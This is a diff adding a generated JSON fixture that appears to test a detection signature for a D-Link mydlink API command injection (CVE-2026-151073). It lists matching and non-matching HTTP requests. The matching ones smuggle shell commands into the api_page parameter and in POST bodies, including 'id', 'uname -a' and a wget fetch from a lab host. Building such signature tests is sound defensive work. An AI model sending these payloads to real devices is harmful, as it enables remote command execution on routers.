@@ -1,0 +1,414 @@
+{
+ "cve": "CVE-2026-151073",
+ "generated_by": "lab/dlink-151073/build-vhost.py",
+ "note": "Every request the signature entry declares, in one list, so the entry and the victim cannot drift (63030's rule). lab/dlink-151073/build-vhost.py writes this and both arm specs from the same entry; the Containerfile checks the copy it baked.",
+ "routes": [
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x%3Bid",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x%3Bid",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=%22;id%3B",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=%22;id%3B",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=\";id;\"",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=\";id;\"",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=\";wget${IFS}http://10.30.0.100:9988/2.txt;\"",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=\";wget${IFS}http://10.30.0.100:9988/2.txt;\"",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x|id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x|id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x%60uname%20-a%60",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x%60uname%20-a%60",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x$(id)",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=x$(id)",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=LOGIN&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=LOGIN&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=Login&api_page=x%3Bid",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=Login&api_page=x%3Bid",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=main.html",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=main.html",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=main",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=main",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=index.html",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=index.html",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=setstatus.html",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=setstatus.html",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=login&api_page=",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=setconfig&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=setconfig&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=getconfig&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=getconfig&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=reboot&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=reboot&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp?api_name=logi&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp?api_name=logi&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/setstatus.asp?api_name=login&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/setstatus.asp?api_name=login&api_page=x;id",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink/mydlink_api.asp",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink/mydlink_api.asp",
+   "variant": "mydlink_asp_login_api_page"
+  },
+  {
+   "body": "api_name=login&api_page=x;id",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": "api_name=login&api_page=%22;id%3B",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": "api_name=login&api_page=\";wget${IFS}http://10.30.0.100:9988/2.txt;\"",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": "ddnsUsername=123123123&api_name=login&api_page=x;id",
+   "group": "positive",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": "api_name=setconfig&api_page=x;id",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": "ddnsUsername=123123123",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": "a=1&b=2",
+   "group": "negative",
+   "method": "POST",
+   "request": "/mydlink_api.ccp",
+   "variant": "mydlink_api_login_body"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/",
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": null,
+   "group": "positive",
+   "method": "GET",
+   "request": "/index.html",
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink.css",
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/mydlink",
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/Mydlink/mydlink_api.asp",
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/login.html",
+   "variant": "mydlink_dispatcher_surface"
+  },
+  {
+   "body": null,
+   "group": "negative",
+   "method": "GET",
+   "request": "/cgi-bin/test.sh",
+   "variant": "mydlink_dispatcher_surface"
+  }
+ ],
+ "store_sha256": "a948f38af0eab3ba905d6888e9b3432e3e996f74f49a27ce49a42d2ea45c116f"
+}
